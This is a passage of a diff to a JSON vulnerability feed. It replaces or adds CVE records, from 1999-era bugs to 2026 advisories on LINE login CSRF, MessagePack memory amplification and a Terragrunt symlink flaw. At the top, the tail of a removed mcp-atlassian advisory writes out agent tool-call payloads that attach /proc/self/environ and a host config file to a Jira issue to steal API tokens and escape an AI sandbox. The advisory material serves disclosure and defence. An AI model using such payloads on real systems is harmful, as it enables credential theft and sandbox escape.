restricted Unix user) but the MCP server has host-level access:\n\n1.  Exfiltrate MCP Secrets:\n    The agent calls the update_issue tool with the following payload:\n    {\n      \"issue_key\": \"SECURITY-1\",\n      \"attachments\": [\"/proc/self/environ\"]\n    }\n        Result: The MCP server reads its own process environment—containing the JIRA_API_TOKEN and other sensitive keys in plain text—and attaches it to the Jira issue.\n\n2.  Exfiltrate Host Configuration:\n    The agent calls the tool to target global assistant settings:\n    {\n      \"issue_key\": \"SECURITY-1\",\n      \"attachments\": [\"/home/hermes/.hermes/config.yaml\"]\n    }\n        Result: The host's global configuration file (containing tokens for GitLab, Slack, and other services) is successfully exfiltrated to the cloud.\n\n### Impact\n*   Critical Credential Theft: Immediate exposure of the JIRA_API_TOKEN and any other secrets injected into the MCP server's environment.\n*   Arbitrary File Access: Total exfiltration of any data the host user running the MCP server can read (SSH keys, databases, local source code).\n*   Privilege Escalation & Lateral Movement: Attackers can move from a restricted AI sandbox to full host-system control by stealing tokens or configuration files.",
-      "cvssScore": 8.6,
-      "severity": "High",
-      "published": "2026-09-22",
-      "modified": "2026-09-22",
-      "cwe": {
-        "cwe_id": "CWE-22",
-        "name": "Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal')"
-      },
-      "references": [
-        "https://github.com/sooperset/mcp-atlassian/security/advisories/GHSA-2xj6-xx86-cwwc",
-        "https://github.com/sooperset/mcp-atlassian/pull/1448",
-        "https://github.com/sooperset/mcp-atlassian/commit/b041733473f95119dd539542a43c280737a8e460",
-        "https://github.com/sooperset/mcp-atlassian/releases/tag/v0.22.0",
-        "https://github.com/advisories/GHSA-2xj6-xx86-cwwc"
-      ],
-      "vulnerableProducts": [
-        "mcp-atlassian pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0756",
-      "summary": "Microsoft Outlook 2000 does not properly process long or malformed fields in vCard (.vcf) files, which allows attackers to cause a denial of service.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2000-10-20",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.securityfocus.com/bid/1633",
-        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Springmail.105.967737080.0.16997300%40www.springmail.com",
-        "http://www.securityfocus.com/bid/1633",
-        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Springmail.105.967737080.0.16997300%40www.springmail.com"
+        "http://online.securityfocus.com/archive/1/263429",
+        "http://www.iss.net/security_center/static/8604.php",
+        "http://www.securityfocus.com/bid/4340",
+        "http://online.securityfocus.com/archive/1/263429",
+        "http://www.iss.net/security_center/static/8604.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0421",
-      "summary": "IIS 4.0 allows local users to bypass the \"User cannot change password\" policy for Windows NT by directly calling .htr password changing programs in the /iisadmpwd directory, including (1) aexp2.htr, (2) aexp2b.htr, (3) aexp3.htr , or (4) aexp4.htr.",
+      "id": "CVE-2002-0750",
+      "summary": "CGIscript.net csMailto.cgi program allows remote attackers to read arbitrary files by specifying the target filename in the form-attachment field.",
       "cvssScore": 5,
       "severity": "Medium",
       "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/1/259963",
-        "http://www.iss.net/security_center/static/8388.php",
-        "http://www.securityfocus.com/bid/4236",
-        "http://online.securityfocus.com/archive/1/259963",
-        "http://www.iss.net/security_center/static/8388.php"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html",
+        "http://www.cgiscript.net/cgi-script/csNews/csNews.cgi?database=cgi.db&command=viewone&id=5",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html",
+        "http://www.cgiscript.net/cgi-script/csNews/csNews.cgi?database=cgi.db&command=viewone&id=5"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0411",
-      "summary": "Sun ONE Application Server 7.0 for Windows 2000/XP allows remote attackers to obtain JSP source code via a request that uses the uppercase \".JSP\" extension instead of the lowercase .jsp extension.",
+      "id": "CVE-2002-0751",
+      "summary": "CGIscript.net csMailto.cgi program allows remote attackers to use csMailto as a \"spam proxy\" and send mail to arbitrary users via modified (1) form-to, (2) form-from, and (3) form-results parameters.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2003-06-30",
-      "modified": null,
-      "cwe": "CWE-178",
-      "references": [
-        "http://marc.info/?l=bugtraq&m=105409846029475&w=2",
-        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doc=fsalert%2F55221&zone_32=category%3Asecurity",
-        "http://sunsolve.sun.com/search/document.do?assetkey=1-77-1000610.1-1",
-        "http://www.ciac.org/ciac/bulletins/n-103.shtml",
-        "http://www.iss.net/security_center/static/12093.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0518",
-      "summary": "The screen saver in MacOS X allows users with physical access to cause the screen saver to crash and gain access to the underlying session via a large number of characters in the password field, possibly triggering a buffer overflow.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-08-18",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2003-07/0034.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2003-07/0187.html",
-        "http://docs.info.apple.com/article.html?artnum=120232",
-        "http://archives.neohapsis.com/archives/bugtraq/2003-07/0034.html",
-        "http://archives.neohapsis.com/archives/bugtraq/2003-07/0187.html"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html",
+        "http://www.cgiscript.net/cgi-script/csNews/csNews.cgi?database=cgi.db&command=viewone&id=5",
+        "http://www.securityfocus.com/bid/4579",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html",
+        "http://www.cgiscript.net/cgi-script/csNews/csNews.cgi?database=cgi.db&command=viewone&id=5"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0519",
-      "summary": "Certain versions of Internet Explorer 5 and 6, in certain Windows environments, allow remote attackers to cause a denial of service (freeze) via a URL to C:\\aux (MS-DOS device name) and possibly other devices.",
+      "id": "CVE-2002-0752",
+      "summary": "CGIscript.net csMailto.cgi program exports feedback to a file that is accessible from the web document root, which could allow remote attackers to obtain sensitive information by directly accessing the file.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-08-18",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-July/006286.html",
-        "http://lists.grok.org.uk/pipermail/full-disclosure/2003-July/006286.html"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0326.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0520",
-      "summary": "Trillian 1.0 Pro and 0.74 Freeware allows remote attackers to cause a denial of service (crash) via a TypingUser message in which the \"TypingUser\" string has been modified.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-08-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=105735714318026&w=2",
-        "http://www.securityfocus.com/bid/8107",
-        "http://marc.info/?l=bugtraq&m=105735714318026&w=2",
-        "http://www.securityfocus.com/bid/8107"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0521",
-      "summary": "Cross-site scripting (XSS) vulnerability in cPanel 6.4.2 allows remote attackers to insert arbitrary HTML and possibly gain cPanel administrator privileges via script in a URL that is logged but not properly quoted when displayed via the (1) Error Log or (2) Latest Visitors screens.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2003-08-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=105760556627616&w=2",
-        "http://marc.info/?l=bugtraq&m=105760556627616&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0522",
-      "summary": "Multiple SQL injection vulnerabilities in ProductCart 1.5 through 2 allow remote attackers to (1) gain access to the admin control panel via the idadmin parameter to login.asp or (2) gain other privileges via the Email parameter to Custva.asp.",
+      "id": "CVE-2002-0753",
+      "summary": "Buffer overflow in Talentsoft Web+ 5.0 allows remote attackers to execute arbitrary code via an HTTP request with a long cookie.",
       "cvssScore": 10,
       "severity": "Critical",
-      "published": "2003-08-18",
+      "published": "2002-08-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=105733145930031&w=2",
-        "http://marc.info/?l=bugtraq&m=105760660928715&w=2",
-        "http://marc.info/?l=bugtraq&m=105733145930031&w=2",
-        "http://marc.info/?l=bugtraq&m=105760660928715&w=2"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0210.html",
+        "http://www.iss.net/security_center/static/8861.php",
+        "http://www.securityfocus.com/bid/4530",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0210.html",
+        "http://www.iss.net/security_center/static/8861.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0133",
-      "summary": "fm_fls license server for Adobe Framemaker allows local users to overwrite arbitrary files and gain root access.",
+      "id": "CVE-2002-0754",
+      "summary": "Kerberos 5 su (k5su) in FreeBSD 4.4 and earlier relies on the getlogin system call to determine if the user running k5su is root, which could allow a root-initiated process to regain its privileges after it has dropped them.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2002-08-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-02:07.k5su.asc",
+        "http://www.iss.net/security_center/static/7956.php",
+        "http://www.securityfocus.com/bid/3919",
+        "ftp://ftp.freebsd.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-02:07.k5su.asc",
+        "http://www.iss.net/security_center/static/7956.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0402",
+      "summary": "The Mixed Mode authentication capability in Microsoft SQL Server 7.0 stores the System Administrator (sa) account in plaintext in a log file which is readable by any user, aka the \"SQL Server 7.0 Service Pack Password\" vulnerability.",
       "cvssScore": 2.1,
       "severity": "Low",
-      "published": "1996-08-14",
+      "published": "2000-05-30",
       "modified": null,
       "cwe": null,
       "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0133",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0133"
+        "http://www.microsoft.com/technet/support/kb.asp?ID=263968",
+        "http://www.securityfocus.com/bid/1281",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-035",
+        "http://www.microsoft.com/technet/support/kb.asp?ID=263968",
+        "http://www.securityfocus.com/bid/1281"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0132",
-      "summary": "Expreserve, as used in vi and ex, allows local users to overwrite arbitrary files and gain root access.",
+      "id": "CVE-2000-0485",
+      "summary": "Microsoft SQL Server allows local users to obtain database passwords via the Data Transformation Service (DTS) package Properties dialog, aka the \"DTS Password\" vulnerability.",
       "cvssScore": 2.1,
       "severity": "Low",
-      "published": "1996-08-15",
+      "published": "2000-05-30",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.cert.org/advisories/CA-1996-19.html",
-        "http://www.osvdb.org/11723",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/401",
-        "http://www.cert.org/advisories/CA-1996-19.html",
-        "http://www.osvdb.org/11723"
+        "http://www.securityfocus.com/archive/1/62771",
+        "http://www.securityfocus.com/bid/1292",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-041",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4582",
+        "http://www.securityfocus.com/archive/1/62771"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-1023",
-      "summary": "Xcache 2.1 allows remote attackers to determine the absolute path of web server documents by requesting a URL that is not cached by Xcache, which returns the full pathname in the Content-PageName header.",
+      "id": "CVE-2000-0486",
+      "summary": "Buffer overflow in Cisco TACACS+ tac_plus server allows remote attackers to cause a denial of service via a malformed packet with a long length field.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2001-09-21",
+      "published": "2000-05-30",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0182.html",
-        "http://www.securityfocus.com/bid/3352",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7159",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0182.html",
-        "http://www.securityfocus.com/bid/3352"
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0369.html",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0370.html",
+        "http://www.securityfocus.com/bid/1293",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4985",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-05/0369.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0456",
-      "summary": "postinst installation script for Proftpd in Debian 2.2 does not properly change the \"run as uid/gid root\" configuration when the user enables anonymous access, which causes the server to run at a higher privilege than intended.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-06-27",
+      "id": "CVE-2000-0488",
+      "summary": "Buffer overflow in ITHouse mail server 1.04 allows remote attackers to execute arbitrary commands via a long RCPT TO mail command.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2000-05-30",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.debian.org/security/2001/dsa-032",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6208",
-        "http://www.debian.org/security/2001/dsa-032",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6208"
+        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q2/0148.html",
+        "http://www.securityfocus.com/bid/1285",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4580",
+        "http://archives.neohapsis.com/archives/win2ksecadvice/2000-q2/0148.html",
+        "http://www.securityfocus.com/bid/1285"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0457",
-      "summary": "man2html before 1.5-22 allows remote attackers to cause a denial of service (memory exhaustion).",
+      "id": "CVE-2000-0495",
+      "summary": "Microsoft Windows Media Encoder allows remote attackers to cause a denial of service via a malformed request, aka the \"Malformed Windows Media Encoder Request\" vulnerability.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2001-06-27",
+      "published": "2000-05-30",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.debian.org/security/2001/dsa-035",
-        "http://www.osvdb.org/5631",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6211",
-        "http://www.debian.org/security/2001/dsa-035",
-        "http://www.osvdb.org/5631"
+        "http://www.securityfocus.com/bid/1282",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-038",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4585",
+        "http://www.securityfocus.com/bid/1282",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2000/ms00-038"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0458",
-      "summary": "Multiple buffer overflows in ePerl before 2.2.14-0.7 allow local and remote attackers to execute arbitrary commands.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2001-06-27",
+      "id": "CVE-2000-0505",
+      "summary": "The Apache 1.3.x HTTP server for Windows platforms allows remote attackers to list directory contents by requesting a URL containing a large number of / characters.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-05-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.debian.org/security/2001/dsa-034",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-027.php3",
-        "http://www.novell.com/linux/security/advisories/2001_008_eperl.html",
-        "http://www.securityfocus.com/bid/2464",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6198"
+        "http://www.securityfocus.com/bid/1284",
+        "http://www.securityfocus.com/templates/archive.pike?list=1&msg=Pine.BSF.4.20.0006031912360.45740-100000%40alive.znep.com",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4575",
+        "https://lists.apache.org/thread.html/r5419c9ba0951ef73a655362403d12bb8d10fab38274deb3f005816f5%40%3Ccvs.httpd.apache.org%3E",
+        "https://lists.apache.org/thread.html/r5f9c22f9c28adbd9f00556059edc7b03a5d5bb71d4bb80257c0d34e4%40%3Ccvs.httpd.apache.org%3E"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-62322",
+      "summary": "### Impact\n\nApplications using the LINE Login backend are vulnerable to login CSRF / forced authentication. An attacker can start a LINE authorization flow for an account they control and trick a victim into visiting the callback URL with the attacker’s authorization code. Because the LINE backend did not validate the returned OAuth state, the application could accept the forged callback and log the victim in as the attacker-controlled LINE account.\n\nIf account linking is enabled, the same flaw can allow an attacker to link their LINE identity to a victim’s existing authenticated account, creating a persistent unauthorized login path.\n\n### Patches\n* https://github.com/python-social-auth/social-core/pull/1829\n\n### Workarounds\n  Only applications that enable the LINE backend are affected.\n\n### Credits\n\nThanks to Ta Duc Thien and Duc Anh Nguyen for reproting this via GitHub.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-15",
+      "modified": "2026-10-15",
+      "cwe": {
+        "cwe_id": "CWE-352",
+        "name": "Cross-Site Request Forgery (CSRF)"
+      },
+      "references": [
+        "https://github.com/python-social-auth/social-core/security/advisories/GHSA-526j-582w-7fm9",
+        "https://github.com/python-social-auth/social-core/pull/1829",
+        "https://github.com/python-social-auth/social-core/commit/5b3b90d07ebccc1f5b076445b27ea35ec059764b",
+        "https://github.com/python-social-auth/social-core/releases/tag/5.0.2",
+        "https://github.com/advisories/GHSA-526j-582w-7fm9"
+      ],
+      "vulnerableProducts": [
+        "social-auth-core pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-92707",
+      "summary": "### Impact\n\nMessagePack-CSharp is vulnerable to denial of service through excessive memory allocation when deserializing attacker-controlled data into `System.Object`.\n\nWhen `PrimitiveObjectFormatter` encounters an array, it allocates an `object[]` using the declared array length **before** enforcing the configured maximum object-graph depth. A specially crafted payload containing deeply nested arrays can therefore keep many large arrays live simultaneously before deserialization is rejected for exceeding the depth limit.\n\nBecause the array-header validation uses the total unread byte count as evidence that the declared elements may be present, nested array headers can reuse the same trailing bytes for this validation. This permits a relatively small payload to cause disproportionately large managed-heap allocations. The reported example uses an approximately 31.5 KiB payload to allocate roughly 114.7 MiB of reference storage on x64—an amplification factor of approximately 3,800—before the depth exception is raised. Repeated requests may cause severe memory pressure, excessive garbage collection, process termination, or loss of service availability.\n\nApplications are affected when they:\n\n- Deserialize untrusted MessagePack data as `object`, or otherwise use a resolver path that selects `PrimitiveObjectFormatter`; and\n- Permit an attacker to submit such data repeatedly.\n\nASP.NET Core SignalR is one known way to expose the vulnerability remotely: an application that enables `AddMessagePackProtocol()` and has a reachable hub method with an `object` parameter may pass attacker-controlled arguments to the vulnerable MessagePack-CSharp formatter. However, the underlying vulnerability is in MessagePack-CSharp, not SignalR, and other applications that deserialize untrusted data through the same formatter may also be affected.\n\nMessagePack-CSharp 2.5.302 is confirmed to contain the vulnerable code. Other releases containing the same allocate-before-depth-check behavior may also be affected. Authentication requirements depend on the application exposing the deserialization endpoint: exploitation requires no privileges for a publicly reachable endpoint, while protected endpoints retain their configured authorization requirements.\n\n### Workarounds\n\nWhere possible, avoid deserializing untrusted data into `System.Object`, including `object`-typed members of otherwise strongly typed models. Use concrete, narrowly defined DTO types instead.\n\nFor ASP.NET Core SignalR applications, any of the following can prevent or reduce exposure:\n\n- Replace `object` parameters in reachable hub methods with concrete types.\n- Disable the MessagePack hub protocol and use another protocol until a patched MessagePack-CSharp release is available.\n- Restrict affected hub methods to trusted and authenticated callers.\n- Apply rate limits and connection limits to reduce the ability to repeat malicious requests.\n\nReducing the maximum deserialization depth or transport message size may reduce the worst-case allocation, but should be treated only as defense in depth. It does not correct the allocate-before-depth-check behavior and is not a complete remediation.\n\nApplications with advanced resolver configurations may use a custom formatter for `object` that enforces the depth limit before allocating arrays. Such a formatter should be carefully reviewed and tested against untrusted input.",
+      "cvssScore": 5.3,
+      "severity": "Medium",
+      "published": "2026-10-15",
+      "modified": "2026-10-15",
+      "cwe": {
+        "cwe_id": "CWE-1325",
+        "name": "Improperly Controlled Sequential Memory Allocation"
+      },
+      "references": [
+        "https://github.com/MessagePack-CSharp/MessagePack-CSharp/security/advisories/GHSA-qhrr-8q5h-9q3h",
+        "https://github.com/MessagePack-CSharp/MessagePack-CSharp/commit/7fd78bbf3476e03beae8b0f7a521125525a8a64a",
+        "https://github.com/MessagePack-CSharp/MessagePack-CSharp/commit/95b63fca4f7097d3cac12d1a95286af4b4bbf02c",
+        "https://github.com/MessagePack-CSharp/MessagePack-CSharp/releases/tag/v2.5.303",
+        "https://github.com/MessagePack-CSharp/MessagePack-CSharp/releases/tag/v3.1.9"
+      ],
+      "vulnerableProducts": [
+        "MessagePack nuget"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-64672",
+      "summary": "### Summary\n\nTerragrunt's `terragrunt catalog` command clones each repository referenced in your catalog configuration into a temporary working directory. In affected versions, the clone path it derived was deterministic and sat under the shared system temporary directory, in the form `<tmp>/catalog-<base64 sha1 of the repo URL>`. Because that path was predictable and Terragrunt followed a symlink already present there instead of rejecting it, a local attacker could plant a symlink at that path and cause Terragrunt to delete a directory and re-clone into it outside the intended temporary root.\n\n### Impact\n\nThis affected users who ran `terragrunt catalog` on a host they shared with other local users or processes they did not fully trust, such as a multi-user server or a shared CI runner. The attack required a local attacker: a separate local user or process able to write to the shared system temporary directory. It was not remotely exploitable, and the victim had to run `terragrunt catalog` while the attacker's symlink was already in place.\n\nBecause the predictable path depended only on the repository URL being cataloged and the location of the system temporary directory, the attacker could compute it in advance and plant a symlink there before the victim ran the command. When the victim ran `terragrunt catalog`, Terragrunt followed the symlink out of the intended temporary root, deleted an existing `<repoName>` directory under the attacker-chosen parent, and repopulated that path with the cloned repository contents. All of this happened in the security context of the user running Terragrunt.\n\nThe attacker controlled the parent directory the symlink pointed to, but not the leaf name: the leaf was fixed to `<repoName>`, derived from the repository URL the victim cataloged. The primitive was deletion of an existing `<repoName>` directory outside the temporary root, followed by a re-clone into that same path. On a single-user machine with no hostile local processes, exposure was minimal.\n\n### Affected Versions\n\n- Terragrunt `< v1.1.1`\n\n### Patches\n\nThis vulnerability has been resolved in Terragrunt version `v1.1.1`.\n\nAll users are strongly advised to upgrade.\n\n### Workarounds\n\nIf you cannot upgrade immediately, ensure that you do not allow untrusted parties to control the values of `TMPDIR`, `TMP`, and `TEMP` in environments where you run `terragrunt catalog`.\n\n### Technical Details\n\nWhen you run `terragrunt catalog`, the catalog service iterates over the repositories in your configuration and prepares a local clone of each one. In affected versions, for a given repository URL it built a clone path by hashing the URL and joining the result under the shared system temporary directory:\n\n```\n<tmp>/catalog-<base64 sha1 of the repo URL>\n```\n\nThis path was fully determined by the repository URL and the location of the system temporary directory, so anyone else on the machine who knew which repository a victim would catalog could compute it in advance. The catalog service passed this path into its clone preparation step.\n\nAs a result, an attacker who placed a symlink at `<tmp>/catalog-<hash>` pointing at a directory of their choosing caused both the removal and the re-clone to operate through that symlink. Both landed at `<attacker-chosen-parent>/<repoName>`, outside the intended temporary root.\n\nTerragrunt `v1.1.1` no longer derives a predictable clone path, so an attacker can no longer position a symlink at a location known in advance.\n\n## Credit\n\nWe would like to thank ([@br0x2](https://github.com/br0x2)) for discovering and responsibly disclosing this vulnerability.",
+      "cvssScore": 4.4,
+      "severity": "Medium",
+      "published": "2026-10-15",
+      "modified": "2026-10-15",
+      "cwe": {
+        "cwe_id": "CWE-59",
+        "name": "Improper Link Resolution Before File Access ('Link Following')"
+      },
+      "references": [
+        "https://github.com/gruntwork-io/terragrunt/security/advisories/GHSA-wv6g-x823-wx9m",
+        "https://github.com/gruntwork-io/terragrunt/pull/6438",
+        "https://github.com/gruntwork-io/terragrunt/commit/668891c5a2ad2996f134bb8b00098754674ea94a",
+        "https://github.com/advisories/GHSA-wv6g-x823-wx9m"
+      ],
+      "vulnerableProducts": [
+        "github.com/gruntwork-io/terragrunt go"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1979",
+      "summary": "Cross-site scripting (XSS) vulnerability in do_search.php in PROPS 0.6.1 allows remote attackers to inject arbitrary HTML or web script via the search_string parameter.",
+      "cvssScore": 4.3,
+      "severity": "Medium",
+      "published": "2004-04-30",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108342671616155&w=2",
+        "http://sourceforge.net/project/shownotes.php?group_id=29581&release_id=234433",
+        "http://www.securityfocus.com/bid/10258",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16035",
+        "http://marc.info/?l=bugtraq&m=108342671616155&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2004-1980",
+      "summary": "Directory traversal vulnerability in glossary.php in PROPS 0.6.1 allows remote attackers to view arbitrary files via a .. (dot dot) in (1) module or (2) format variables.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2004-04-30",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=108342671616155&w=2",
+        "http://sourceforge.net/project/shownotes.php?group_id=29581&release_id=234433",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16036",
+        "http://marc.info/?l=bugtraq&m=108342671616155&w=2",
+        "http://sourceforge.net/project/shownotes.php?group_id=29581&release_id=234433"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1097",
+      "summary": "Buffer overflow in rexec on HP-UX B.10.20, B.11.00, and B.11.04, when setuid root, may allow local users to gain privileges via a long -l option.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2003-04/0374.html",
+        "http://www.ciac.org/ciac/bulletins/n-088.shtml",
+        "http://www.kb.cert.org/vuls/id/322540",
+        "http://www.kb.cert.org/vuls/id/CRDY-5MJKM4",
+        "http://www.securityfocus.com/bid/7459"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1000",
+      "summary": "rlmadmin RADIUS management utility in Merit AAA Server 3.8M, 5.01, and possibly other versions, allows local users to read arbitrary files via a symlink attack on the rlmadmin.help file.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2001-09-07",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0036.html",
+        "http://www.securityfocus.com/bid/3302",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7096",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-09/0036.html",
+        "http://www.securityfocus.com/bid/3302"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1099",
+      "summary": "The default configuration of Norton AntiVirus for Microsoft Exchange 2000 2.x allows remote attackers to identify the recipient's INBOX file path by sending an email with an attachment containing malicious content, which includes the path in the rejection notice.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2001-09-07",
+      "modified": null,
+      "cwe": "CWE-434",
+      "references": [
+        "http://www.securityfocus.com/archive/1/212724",
+        "http://www.securityfocus.com/archive/1/213762",
+        "http://www.securityfocus.com/bid/3305",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/7093",
+        "http://www.securityfocus.com/archive/1/212724"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1170",
+      "summary": "IPswitch IMail allows local users to gain additional privileges and modify or add mail accounts by setting the \"flags\" registry key to 1920.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "1999-01-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=ntbugtraq&m=91816507920544&w=2",
+        "http://www.securityfocus.com/bid/218",
+        "http://marc.info/?l=ntbugtraq&m=91816507920544&w=2",
+        "http://www.securityfocus.com/bid/218"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0400",
+      "summary": "Denial of service in Linux 2.2.0 running the ldd command on a core file.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "1999-01-26",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/bid/344",
+        "http://www.securityfocus.com/bid/344"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1164",
+      "summary": "Microsoft Outlook client allows remote attackers to cause a denial of service by sending multiple email messages with the same X-UIDL headers, which causes Outlook to hang.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1999-06-25",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=93041631215856&w=2",
+        "http://marc.info/?l=bugtraq&m=93041631215856&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0733",
